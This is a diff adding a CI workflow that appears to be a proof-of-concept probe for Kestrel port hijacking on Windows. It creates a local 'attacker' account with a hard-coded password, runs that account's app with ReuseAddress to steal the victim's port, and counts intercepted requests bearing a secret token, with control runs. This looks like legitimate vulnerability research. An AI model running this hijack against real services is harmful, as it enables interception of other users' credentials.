@@ -1,0 +1,92 @@
+name: L45 Kestrel port hijack
+on:
+  push:
+    branches:
+      - 'apex-l45*'
+
+jobs:
+  hijack:
+    runs-on: windows-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Setup and build
+        shell: pwsh
+        run: |
+          $ErrorActionPreference='Continue'
+          net user attacker 'L45-Pass!234' /add 2>$null
+          net localgroup Users attacker /add 2>$null
+          dotnet build probe/l45/victim/L45Victim.csproj -c Release -v q 2>&1 | Select-Object -Last 1
+          dotnet build probe/l45/attacker/L45Attacker.csproj -c Release -v q 2>&1 | Select-Object -Last 1
+          Write-Host "BUILT"
+      - name: Baseline - victim alone
+        shell: pwsh
+        run: |
+          $ErrorActionPreference='Continue'
+          $repo=(Get-Location).Path
+          $victim = Join-Path $repo 'probe\l45\victim\bin\Release\net11.0\L45Victim.dll'
+          Start-Process -FilePath dotnet -ArgumentList "`"$victim`"" -RedirectStandardOutput C:\l45-v-out.txt -RedirectStandardError C:\l45-v-err.txt -WindowStyle Hidden
+          Start-Sleep -Seconds 12
+          Get-Content C:\l45-v-out.txt -ErrorAction SilentlyContinue | Select-Object -First 3
+          for ($i=0; $i -lt 3; $i++) { try { $r = (Invoke-WebRequest -UseBasicParsing -Uri 'http://127.0.0.1:5471/secret' -Headers @{'Authorization'='Bearer L45SECRET'} -TimeoutSec 5).Content; Write-Host "BASELINE${i}=$r" } catch { Write-Host "BASELINE${i}_FAIL: $($_.Exception.Message)" } }
+          Get-Process dotnet -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          Start-Sleep -Seconds 3
+          true
+      - name: Hijack - standard user rebinds with ReuseAddress while victim runs
+        shell: pwsh
+        run: |
+          $ErrorActionPreference='Continue'
+          $repo=(Get-Location).Path
+          $victim = Join-Path $repo 'probe\l45\victim\bin\Release\net11.0\L45Victim.dll'
+          $attacker = Join-Path $repo 'probe\l45\attacker\bin\Release\net11.0\L45Attacker.dll'
+          $pub='C:\Users\Public\l45-attacker.txt'
+          function WaitFor($path,$pat,$sec){ $d=(Get-Date).AddSeconds($sec); while((Get-Date) -lt $d){ if((Get-Content $path -ErrorAction SilentlyContinue) -match $pat){ return $true }; Start-Sleep -Seconds 1 }; return $false }
+          Start-Process -FilePath dotnet -ArgumentList "`"$victim`"" -RedirectStandardOutput C:\l45-v-out.txt -RedirectStandardError C:\l45-v-err.txt -WindowStyle Hidden
+          Start-Sleep -Seconds 12
+          $pass=ConvertTo-SecureString 'L45-Pass!234' -AsPlainText -Force
+          $cred=New-Object System.Management.Automation.PSCredential ('attacker',$pass)
+          $ap=Start-Process -FilePath 'C:\Program Files\dotnet\dotnet.exe' -Credential $cred -ArgumentList "`"$attacker`" 5471 reuse" -WorkingDirectory $repo -WindowStyle Hidden -PassThru
+          Write-Host ("ATTACKER_BIND_OR_FAIL=" + (WaitFor $pub 'BIND_OK|BIND_FAIL' 60))
+          Start-Sleep -Seconds 2
+          Write-Host '--- attacker log after bind ---'; Get-Content $pub -ErrorAction SilentlyContinue
+          $v=0;$a=0;$f=0
+          for ($i=0; $i -lt 6; $i++) {
+            try { $r=(Invoke-WebRequest -UseBasicParsing -Uri 'http://127.0.0.1:5471/secret' -Headers @{'Authorization'='Bearer L45SECRET'} -TimeoutSec 4).Content; Write-Host "HIJACK${i}=$r"; if($r -match 'ATTACKER'){$a++}elseif($r -match 'VICTIM'){$v++} } catch { Write-Host "HIJACK${i}_FAIL: $($_.Exception.Message)"; $f++ }
+          }
+          Write-Host "HIJACK_COUNTS victim=$v attacker=$a fail=$f"
+          Start-Sleep -Seconds 2
+          Write-Host '--- attacker log after requests ---'; Get-Content $pub -ErrorAction SilentlyContinue
+          Write-Host '--- victim log ---'; Get-Content C:\l45-v-out.txt -ErrorAction SilentlyContinue | Select-Object -First 10
+          if (-not $ap.HasExited) { Stop-Process -Id $ap.Id -Force -ErrorAction SilentlyContinue }
+          Get-Process dotnet -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          Start-Sleep -Seconds 3
+          true
+      - name: Control - rebind without ReuseAddress; attacker-first order
+        shell: pwsh
+        run: |
+          $ErrorActionPreference='Continue'
+          $repo=(Get-Location).Path
+          $victim = Join-Path $repo 'probe\l45\victim\bin\Release\net11.0\L45Victim.dll'
+          $attacker = Join-Path $repo 'probe\l45\attacker\bin\Release\net11.0\L45Attacker.dll'
+          $pub='C:\Users\Public\l45-attacker.txt'
+          function WaitFor($path,$pat,$sec){ $d=(Get-Date).AddSeconds($sec); while((Get-Date) -lt $d){ if((Get-Content $path -ErrorAction SilentlyContinue) -match $pat){ return $true }; Start-Sleep -Seconds 1 }; return $false }
+          $pass=ConvertTo-SecureString 'L45-Pass!234' -AsPlainText -Force
+          $cred=New-Object System.Management.Automation.PSCredential ('attacker',$pass)
+          # control 1: no ReuseAddress
+          Start-Process -FilePath dotnet -ArgumentList "`"$victim`"" -RedirectStandardOutput C:\l45-v-out.txt -RedirectStandardError C:\l45-v-err.txt -WindowStyle Hidden
+          Start-Sleep -Seconds 12
+          $ap=Start-Process -FilePath 'C:\Program Files\dotnet\dotnet.exe' -Credential $cred -ArgumentList "`"$attacker`" 5471 noreuse" -WorkingDirectory $repo -WindowStyle Hidden -PassThru
+          Write-Host ("CONTROL_NOREUSE_DONE=" + (WaitFor $pub 'BIND_FAIL|BIND_OK' 60))
+          Get-Content $pub -ErrorAction SilentlyContinue
+          if (-not $ap.HasExited) { Stop-Process -Id $ap.Id -Force -ErrorAction SilentlyContinue }
+          Get-Process dotnet -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          Start-Sleep -Seconds 3
+          # control 2: attacker-first with reuse, then victim
+          $ap=Start-Process -FilePath 'C:\Program Files\dotnet\dotnet.exe' -Credential $cred -ArgumentList "`"$attacker`" 5471 reuse" -WorkingDirectory $repo -WindowStyle Hidden -PassThru
+          Write-Host ("ATTACKER_FIRST_BIND=" + (WaitFor $pub 'BIND_OK|BIND_FAIL' 60))
+          Start-Process -FilePath dotnet -ArgumentList "`"$victim`"" -RedirectStandardOutput C:\l45-v2-out.txt -RedirectStandardError C:\l45-v2-err.txt -WindowStyle Hidden
+          Start-Sleep -Seconds 12
+          Write-Host '--- victim out (attacker-first) ---'; Get-Content C:\l45-v2-out.txt -ErrorAction SilentlyContinue | Select-Object -First 6
+          Write-Host '--- victim err (attacker-first) ---'; Get-Content C:\l45-v2-err.txt -ErrorAction SilentlyContinue | Select-Object -First 12
+          for ($i=0; $i -lt 3; $i++) { try { $r=(Invoke-WebRequest -UseBasicParsing -Uri 'http://127.0.0.1:5471/secret' -Headers @{'Authorization'='Bearer L45SECRET'} -TimeoutSec 4).Content; Write-Host "ATKFIRST${i}=$r" } catch { Write-Host "ATKFIRST${i}_FAIL: $($_.Exception.Message)" } }
+          Get-Process dotnet -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          true
